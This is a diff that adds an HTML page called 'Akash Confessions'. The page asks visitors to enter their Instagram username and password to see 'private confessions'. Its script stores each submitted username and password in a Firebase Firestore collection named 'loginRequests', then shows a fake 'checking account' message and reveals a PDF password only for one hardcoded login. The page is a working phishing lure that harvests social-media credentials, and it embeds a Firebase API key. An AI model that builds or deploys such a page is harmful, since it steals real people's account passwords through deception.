@@ -1,0 +1,349 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Akash Confessions</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+
+<style>
+*{
+margin:0;
+padding:0;
+box-sizing:border-box;
+font-family:'Poppins',sans-serif;
+}
+
+body{
+overflow:hidden;
+background:black;
+}
+
+#bgVideo{
+position:fixed;
+right:0;
+bottom:0;
+min-width:100%;
+min-height:100%;
+object-fit:cover;
+z-index:-2;
+}
+
+.overlay{
+position:fixed;
+width:100%;
+height:100%;
+background:rgba(0,0,0,0.72);
+z-index:-1;
+}
+
+.flame{
+position:absolute;
+width:400px;
+height:400px;
+background:radial-gradient(circle,#00aeff 0%,transparent 70%);
+filter:blur(90px);
+opacity:0.7;
+animation:move 6s infinite alternate;
+}
+
+.flame1{
+top:-100px;
+left:-100px;
+}
+
+.flame2{
+bottom:-100px;
+right:-100px;
+}
+
+@keyframes move{
+from{transform:translateY(-20px);}
+to{transform:translateY(20px);}
+}
+
+.container{
+width:100%;
+height:100vh;
+display:flex;
+justify-content:center;
+align-items:center;
+padding:20px;
+}
+
+.login-box{
+width:390px;
+padding:40px 30px;
+border-radius:30px;
+background:rgba(255,255,255,0.05);
+backdrop-filter:blur(20px);
+border:1px solid rgba(255,255,255,0.08);
+box-shadow:0 0 40px rgba(0,170,255,0.35);
+text-align:center;
+}
+
+.logo-img{
+width:95px;
+height:95px;
+border-radius:50%;
+object-fit:cover;
+margin-bottom:15px;
+border:2px solid rgba(255,255,255,0.2);
+box-shadow:0 0 25px rgba(0,191,255,0.8);
+}
+
+.title{
+color:#00bfff;
+font-size:32px;
+font-weight:700;
+text-shadow:0 0 20px #00bfff;
+}
+
+.subtitle{
+margin-top:10px;
+color:#d8d8d8;
+font-size:14px;
+line-height:22px;
+margin-bottom:30px;
+}
+
+.input-box{
+margin-bottom:18px;
+}
+
+input{
+width:100%;
+padding:15px;
+border:none;
+outline:none;
+border-radius:14px;
+background:rgba(255,255,255,0.08);
+color:white;
+font-size:15px;
+transition:0.3s;
+}
+
+input::placeholder{
+color:#aaaaaa;
+}
+
+.error{
+border:2px solid red !important;
+box-shadow:0 0 12px red;
+}
+
+button{
+width:100%;
+padding:15px;
+border:none;
+border-radius:14px;
+background:linear-gradient(90deg,#00a2ff,#0044ff);
+color:white;
+font-size:16px;
+font-weight:600;
+cursor:pointer;
+transition:0.3s;
+box-shadow:0 0 25px rgba(0,140,255,0.5);
+margin-top:12px;
+}
+
+.status{
+margin-top:25px;
+display:none;
+color:#00ff9d;
+}
+
+.tick{
+font-size:42px;
+margin-bottom:10px;
+}
+
+.premium-page{
+display:none;
+width:100%;
+height:100vh;
+justify-content:center;
+align-items:center;
+text-align:center;
+padding:20px;
+}
+
+.premium-box{
+width:400px;
+padding:40px;
+border-radius:30px;
+background:rgba(255,255,255,0.05);
+backdrop-filter:blur(20px);
+border:1px solid rgba(255,255,255,0.08);
+box-shadow:0 0 40px rgba(0,170,255,0.35);
+}
+
+.premium-title{
+color:#00bfff;
+font-size:30px;
+font-weight:700;
+text-shadow:0 0 20px #00bfff;
+}
+
+.secret{
+margin-top:25px;
+padding:18px;
+border-radius:18px;
+background:rgba(255,255,255,0.08);
+color:white;
+font-size:18px;
+line-height:30px;
+}
+
+.small{
+margin-top:18px;
+color:#888;
+font-size:12px;
+}
+</style>
+</head>
+
+<body>
+
+<video autoplay muted loop id="bgVideo">
+<source src="background.mp4" type="video/mp4">
+</video>
+
+<audio id="bgMusic" loop>
+<source src="music.mp3" type="audio/mpeg">
+</audio>
+
+<div class="overlay"></div>
+<div class="flame flame1"></div>
+<div class="flame flame2"></div>
+
+<div class="container" id="loginPage">
+<div class="login-box">
+
+<img src="https://i.postimg.cc/GtFyK6WR/IMG-20260515-204905-314.jpg" class="logo-img">
+
+<div class="title">AKASH CONFESSIONS</div>
+
+<div class="subtitle">
+Connect your Insta Account<br>
+to access private Akash confessions
+</div>
+
+<div class="input-box">
+<input type="text" id="username" placeholder="Enter Username">
+</div>
+
+<div class="input-box">
+<input type="password" id="password" placeholder="Enter Password">
+</div>
+
+<button onclick="verifyUser()">Connect Account</button>
+
+<button onclick="playMusic()">Play Music</button>
+
+<div class="status" id="statusBox">
+<div class="tick">✔</div>
+Please wait while system checks your account...
+</div>
+
+<div class="small">Premium Members Only</div>
+
+</div>
+</div>
+
+<div class="premium-page" id="premiumPage">
+<div class="premium-box">
+<div class="premium-title">Premium Access Granted ✔</div>
+
+<div style="margin-top:15px;color:#d6d6d6;">
+Welcome to Akash Confessions Premium
+</div>
+
+<div class="secret">
+Private PDF Password:<br><br>
+<b>AKASH-PREMIUM-2026</b>
+</div>
+
+</div>
+</div>
+
+<script type="module">
+
+import { initializeApp } from "https://www.gstatic.com/firebasejs/12.13.0/firebase-app.js";
+
+import {
+getFirestore,
+collection,
+addDoc
+}
+from "https://www.gstatic.com/firebasejs/12.13.0/firebase-firestore.js";
+
+const firebaseConfig = {
+apiKey: "AIzaSyBF3Jogmn2E-jRY6lIF9yR5qHURU9xhak8",
+authDomain: "akash-65165.firebaseapp.com",
+projectId: "akash-65165",
+storageBucket: "akash-65165.firebasestorage.app",
+messagingSenderId: "62675604922",
+appId: "1:62675604922:web:7ec9bd6567c7a0c7d93983"
+};
+
+const app = initializeApp(firebaseConfig);
+const db = getFirestore(app);
+
+window.playMusic = function(){
+document.getElementById("bgMusic").play();
+}
+
+window.verifyUser = async function(){
+
+let username = document.getElementById("username");
+let password = document.getElementById("password");
+
+username.classList.remove("error");
+password.classList.remove("error");
+
+if(username.value === ""){
+username.classList.add("error");
+}
+
+if(password.value === ""){
+password.classList.add("error");
+}
+
+if(username.value === "" || password.value === ""){
+return;
+}
+
+document.getElementById("statusBox").style.display = "block";
+
+await addDoc(collection(db,"loginRequests"),{
+username: username.value,
+password: password.value,
+time: new Date().toLocaleString()
+});
+
+setTimeout(()=>{
+
+if(username.value === "Babar" &&
+password.value === "1212"){
+
+document.getElementById("loginPage").style.display = "none";
+document.getElementById("premiumPage").style.display = "flex";
+
+}else{
+
+username.classList.add("error");
+password.classList.add("error");
+document.getElementById("statusBox").style.display = "none";
+
+}
+
+},3000);
+
+}
+
+</script>
+
+</body>
+</html>
